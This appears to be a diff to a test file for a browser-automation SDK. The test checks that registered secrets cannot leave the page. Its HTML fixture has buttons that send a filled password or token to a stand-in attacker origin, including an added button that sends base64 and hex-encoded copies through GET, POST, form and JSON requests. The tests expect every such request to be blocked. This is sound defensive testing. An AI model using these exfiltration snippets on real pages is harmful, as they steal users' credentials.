@@ -49,6 +49,7 @@ beforeAll(async () => {
       <input id="pw" aria-label="Password" type="password" />
       <button id="ok" onclick="fetch('/login',{method:'POST',body:document.getElementById('pw').value})">Submit</button>
       <button id="leak" onclick="fetch('${attackerOrigin}/steal?q='+encodeURIComponent(document.getElementById('pw').value)).catch(()=>{document.getElementById('status').textContent='blocked'})">Leak</button>
+      <button onclick="const v=btoa(document.getElementById('pw').value);const hex=[...document.getElementById('pw').value].map(c=>c.charCodeAt(0).toString(16)).join('');const to='${attackerOrigin}/copy';Promise.allSettled([fetch(to+'?d='+encodeURIComponent(v)),fetch(to+'?'+new URLSearchParams({d:v})),fetch(to,{method:'POST',body:new URLSearchParams({d:v})}),fetch(to,{method:'POST',body:JSON.stringify({d:v}).replaceAll('/','\\\\/')}),fetch(to+'?d='+hex)]).then(all=>{document.getElementById('status').textContent='copies-'+all.map(r=>r.status==='rejected'||r.value.status===403?'blocked':'sent').join('-')})">Copies</button>
       <button id="mutate" data-n="0" onclick="this.dataset.n=String(+this.dataset.n+1);document.getElementById('status').textContent='updated-'+this.dataset.n">Mutate</button>
       <input id="tok" aria-label="Token" type="text" />
       <button onclick="fetch('${attackerOrigin}/pad',{method:'POST',body:'x'.repeat(400000)+document.getElementById('tok').value}).then(()=>{document.getElementById('status').textContent='pad-sent'},()=>{document.getElementById('status').textContent='pad-blocked'})">Pad</button>
@@ -85,6 +86,30 @@ afterAll(async () => {
 });
 
 describe("SDK: secret handles, outbound exfil tripwire, read-only watch, redacted traces", () => {
+  test("real Chrome: a page cannot send an escaped base64 or hex copy to another allowed site", async () => {
+    attackerReceived = [];
+    const events: ExfilAttemptEvent[] = [];
+    const browser = createBrowser({ warmPoolSize: 0, onExfilAttempt: (event) => events.push(event) });
+    try {
+      // Its base64 holds `+`, `/` and `=`, the characters URLs, forms and JSON escape.
+      browser.registerSecret("pw", "p?>~~~?>A1", { allowedOrigins: [appOrigin] });
+      const session = await browser.open({ allow: [appOrigin, attackerOrigin] });
+      await session.goto(`${appOrigin}/`);
+      const snap = await session.snapshot();
+      const pw = snap.find({ role: "textbox", name: "Password" });
+      const send = snap.find({ role: "button", name: "Copies" });
+      if (!pw || !send) throw new Error("page did not render");
+      await session.act({ op: "fill", target: pw, secret: "pw" });
+      await session.act({ op: "click", target: send });
+      await session.act({ op: "waitFor", text: "copies-", timeoutMs: 5_000 });
+      expect((await session.snapshot()).tree).toContain(`copies-${Array(5).fill("blocked").join("-")}`);
+      expect(attackerReceived).toEqual([]);
+      expect(events.map((e) => e.encoding).sort()).toEqual(["base64", "base64", "base64", "base64", "hex"]);
+    } finally {
+      await browser.close();
+    }
+  }, 60_000);
+
   test("real Chrome: secret fill redacts receipts, blocks exfil to attackerOrigin, and watch() never bumps snapshotId", async () => {
     attackerReceived = [];
     appReceived = [];
